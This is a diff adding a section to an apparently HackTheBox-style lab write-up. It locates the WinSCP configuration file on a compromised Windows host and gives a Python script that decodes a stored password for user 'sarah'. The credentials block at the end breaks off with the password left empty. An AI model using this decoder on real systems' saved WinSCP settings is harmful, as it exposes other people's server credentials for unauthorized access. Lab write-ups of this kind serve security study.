@@ -62,3 +62,49 @@ in /svc_web/Desktop/user.txt
 fc5fe39506801086d51a4d2e3c51a564
 ```
 
+<h6>C:\Program Files\WinSCP</h6>
+
+in the directory C:\Program Files\WinSCP\winSCP.ini 
+
+<img width="915" height="590" alt="Screenshot 2026-12-12 at 16 02 55" src="https://github.com/user-attachments/assets/5724cd28-2580-47f0-8209-e2f0008a0114" />
+
+
+password reversing script ::(WinSCP algorithm)
+```
+def decrypt(bData):
+    return ~(bData ^ 0xA3) % 256
+
+def decryptWinSCP(hexPassword, sHostname, sUsername):
+    bPassword = bytes.fromhex(hexPassword)
+    
+    # Check version and get length
+    if decrypt(bPassword[0]) == 0xFF: 
+        bPassword = bPassword[1:]
+        iLen = decrypt(bPassword[1])
+    else: 
+        iLen = decrypt(bPassword[0])
+        iOffset = decrypt(bPassword[2])
+        bPassword = bPassword[3 + iOffset:]
+    
+    # Decrypt all bytes to characters
+    sResult = ''
+    for bChar in bPassword:
+        sResult += chr(decrypt(bChar))
+    
+    sResult = sResult[:iLen] # Cut off at the known length
+    
+    # Remove Hostname and Username from the start
+    if (sUsername.lower() + sHostname.lower()) in sResult.lower():
+        return sResult[len(sHostname) + len(sUsername):]
+    else:
+        return sResult
+
+# Your values
+hex_str = "A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D32126B7DE3D1E8D8816AF182FABE53"
+print(decryptWinSCP(hex_str, "dc.darktrust.htb", "sarah"))
+```
+
+creds ::
+```
+username :: Sarah 
+Password :: 
